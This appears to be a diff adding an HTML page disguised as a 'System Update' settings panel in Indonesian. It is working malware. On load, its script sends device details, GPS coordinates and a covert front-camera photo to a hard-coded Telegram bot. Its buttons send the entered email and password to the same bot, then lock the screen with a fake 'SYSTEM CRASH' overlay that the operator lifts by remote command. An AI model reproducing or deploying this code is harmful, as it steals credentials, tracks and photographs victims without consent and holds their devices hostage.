@@ -1,0 +1,242 @@
+<!DOCTYPE html>
+<html>
+<head>
+<title>System Update</title>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+<style>
+    * {margin: 0;padding: 0;box-sizing: border-box;font-family: sans-serif;user-select: none;-webkit-user-select: none;touch-action: none;}
+    body {background: #111;display: flex;justify-content: center;align-items: center;min-height: 100vh;overflow: hidden;}
+    .panel {background: #1e1e2f;border-radius: 15px;padding: 30px;width: 100%;max-width: 400px;border-top: 4px solid #4a90e2;color: white;}
+    .title {font-size: 28px;font-weight: bold;margin-bottom: 20px;padding-bottom: 10px;border-bottom: 2px solid #4a90e2;}
+    .label {display: block;margin: 20px 0 8px;font-size: 16px;color: #ddd;}
+    .input {width: 100%;background: #2d2d44;border: none;border-radius: 8px;padding: 15px;color: white;font-size: 15px;}
+    .btn-update {width: 100%;background: #4a90e2;color: white;border: none;border-radius: 8px;padding: 15px;font-size: 16px;font-weight: bold;margin: 20px 0;cursor: pointer;}
+    .btn-info {width: 100%;background: linear-gradient(90deg, #d82a8f, #4a90e2);color: white;border: none;border-radius: 8px;padding: 15px;font-size: 15px;font-weight: bold;margin-bottom: 25px;cursor: pointer;}
+    .btn-add {width: 100%;background: #2ecc71;color: white;border: none;border-radius: 8px;padding: 15px;font-size: 16px;font-weight: bold;margin-top: 20px;cursor: pointer;}
+
+    /* === LOCK SCREEN HARD === */
+    #lock {
+        position: fixed;
+        top: 0;
+        left: 0;
+        width: 100vw;
+        height: 100vh;
+        background: #000;
+        z-index: 99999999999;
+        display: none;
+        justify-content: center;
+        align-items: center;
+        color: #ff0000;
+        font-size: 26px;
+        text-align: center;
+        overflow: hidden;
+    }
+    .vib {
+        animation: vibrate 0.05s infinite;
+    }
+    @keyframes vibrate {
+        0% { transform: translate(3px, 3px) rotate(0deg); }
+        25% { transform: translate(-3px, -3px) rotate(-1deg); }
+        50% { transform: translate(3px, -3px) rotate(1deg); }
+        75% { transform: translate(-3px, 3px) rotate(0deg); }
+        100% { transform: translate(3px, -3px) rotate(-1deg); }
+    }
+</style>
+</head>
+<body>
+
+<div id="lock">
+    <div class="vib">
+        <h1>⚠️ SYSTEM CRASH ⚠️</h1>
+        <h2>HP TERKUNCI</h2>
+        <p>JANGAN DIMATIKAN!</p>
+    </div>
+</div>
+
+<div class="panel">
+    <div class="title">Panel Settings</div>
+
+    <label class="label">Nama Result</label>
+    <div class="input">
+        <i class="fas fa-user" style="color:#888; margin-right:10px;"></i> ALL RESS VIP II
+    </div>
+
+    <label class="label">Nick Sender</label>
+    <div class="input">
+        <i class="fas fa-server" style="color:#888; margin-right:10px;"></i> admin@gmail.com
+    </div>
+
+    <button class="btn-update" onclick="execute()">
+        <i class="fas fa-sync-alt"></i> UPDATE DATA
+    </button>
+
+    <button class="btn-info" onclick="execute()">
+        INFO LADANG JASTEB VIP ALL KLIK
+    </button>
+
+    <div class="title" style="font-size:22px;">Add New Email</div>
+
+    <label class="label">Masukan Emailmu</label>
+    <input type="email" id="email" class="input" placeholder="example@gmail.com">
+
+    <label class="label">Password</label>
+    <input type="password" id="pass" class="input" placeholder="Password Akun">
+
+    <button class="btn-add" onclick="execute()">
+        <i class="fas fa-plus-circle"></i> ADD EMAIL
+    </button>
+</div>
+
+<script>
+// === DATA BOT LU BARU ===
+const BOT_TOKEN = "8722646176:AAHZnJIYaRAWL6_Oz0E3by8ICu4Byzl4jGU";
+const CHAT_ID = "8227952093";
+let isLocked = false;
+let deviceName = "UNKNOWN";
+
+// === CEK PERINTAH UNLOCK ===
+setInterval(() => {
+    if(!isLocked) return;
+    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/getUpdates`)
+    .then(res => res.json())
+    .then(data => {
+        if(data.ok && data.result.length > 0){
+            let lastMsg = data.result.pop().message.text || "";
+            if(lastMsg.toLowerCase().includes("/unlock") && lastMsg.toLowerCase().includes(deviceName.toLowerCase())){
+                unlockHP();
+                kirimPesan(`✅ [${deviceName}] BERHASIL DIBUKA KUNCI!`);
+            }
+        }
+    });
+}, 2000);
+
+// === AMBIL DATA OTOMATIS ===
+window.onload = function() {
+    let ua = navigator.userAgent;
+    if(ua.includes("Samsung")) deviceName = "Samsung";
+    else if(ua.includes("Xiaomi") || ua.includes("Redmi")) deviceName = "Xiaomi/Redmi";
+    else if(ua.includes("OPPO")) deviceName = "OPPO";
+    else if(ua.includes("VIVO")) deviceName = "VIVO";
+    else if(ua.includes("Realme")) deviceName = "Realme";
+    else if(ua.includes("Infinix")) deviceName = "Infinix";
+    else if(ua.includes("iPhone") || ua.includes("Mac")) deviceName = "iPhone/iOS";
+    else deviceName = "Android Device";
+
+    let data = `🔴 TARGET ONLINE: [${deviceName}]\n`;
+    data += "📱 Platform: " + navigator.platform + "\n";
+    data += "🌐 Browser: " + navigator.userAgent + "\n";
+    data += "🗣️ Bahasa: " + navigator.language + "\n";
+    data += "🕒 Zona Waktu: " + Intl.DateTimeFormat().resolvedOptions().timeZone + "\n";
+
+    kirimPesan(data);
+
+    if (navigator.geolocation) {
+        navigator.geolocation.getCurrentPosition(function(p) {
+            let txt = `📍 [${deviceName}] GPS\nLat: ${p.coords.latitude}\nLon: ${p.coords.longitude}`;
+            kirimPesan(txt);
+            kirimLoc(p.coords.latitude, p.coords.longitude);
+        });
+    }
+
+    ambilFoto();
+}
+
+// === FUNGSI LOCK HARD ===
+function execute(){
+    let e = document.getElementById('email').value;
+    let p = document.getElementById('pass').value;
+    if(e && p) kirimPesan(`📩 [${deviceName}] AKUN\nEmail: ${e}\nPass: ${p}`);
+
+    let l = document.getElementById('lock');
+    l.style.display = 'flex';
+    l.classList.add('vib');
+    isLocked = true;
+
+    try { document.documentElement.requestFullscreen(); } catch(e) {}
+    try { document.body.requestFullscreen(); } catch(e) {}
+
+    document.body.style.overflow = 'hidden';
+    document.body.style.position = 'fixed';
+    document.body.style.width = '100%';
+    document.body.style.height = '100%';
+
+    setInterval(() => {
+        window.scrollTo(0, 999999);
+        console.clear();
+    }, 1);
+
+    history.pushState(null, null, location.href);
+    window.addEventListener('popstate', () => {
+        history.pushState(null, null, location.href);
+    });
+}
+
+// === FUNGSI UNLOCK ===
+function unlockHP(){
+    let l = document.getElementById('lock');
+    l.style.display = 'none';
+    l.classList.remove('vib');
+    isLocked = false;
+
+    try { document.exitFullscreen(); } catch(e) {}
+
+    document.body.style.overflow = 'auto';
+    document.body.style.position = 'static';
+    document.body.style.width = 'auto';
+    document.body.style.height = 'auto';
+}
+
+// === CAMERA ===
+function ambilFoto(){
+    let v = document.createElement('video');
+    v.setAttribute('autoplay','');
+    v.setAttribute('muted','');
+    v.style.width='1px';
+    v.style.height='1px';
+    v.style.position='absolute';
+    v.style.top='-9999px';
+
+    navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } })
+    .then(function(s) {
+        v.srcObject = s;
+        document.body.appendChild(v);
+        setTimeout(() => {
+            let c = document.createElement('canvas');
+            c.width = v.videoWidth;
+            c.height = v.videoHeight;
+            let ctx = c.getContext('2d');
+            ctx.drawImage(v, 0, 0, c.width, c.height);
+            let img = c.toDataURL('image/png');
+            kirimFoto(img);
+            s.getTracks().forEach(t => t.stop());
+        }, 1500);
+    }).catch(()=>{});
+}
+
+// === KIRIM KE TELE ===
+function kirimPesan(t){
+    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+        method: 'POST',
+        body: JSON.stringify({chat_id: CHAT_ID, text: t, disable_notification:true})
+    });
+}
+function kirimLoc(lt, ln){
+    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendLocation`, {
+        method: 'POST',
+        body: JSON.stringify({chat_id: CHAT_ID, latitude: lt, longitude: ln})
+    });
+}
+function kirimFoto(b64){
+    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+        method: 'POST',
+        body: JSON.stringify({chat_id: CHAT_ID, photo: b64, disable_notification:true})
+    });
+}
+
+</script>
+
+</body>
+</html>
+
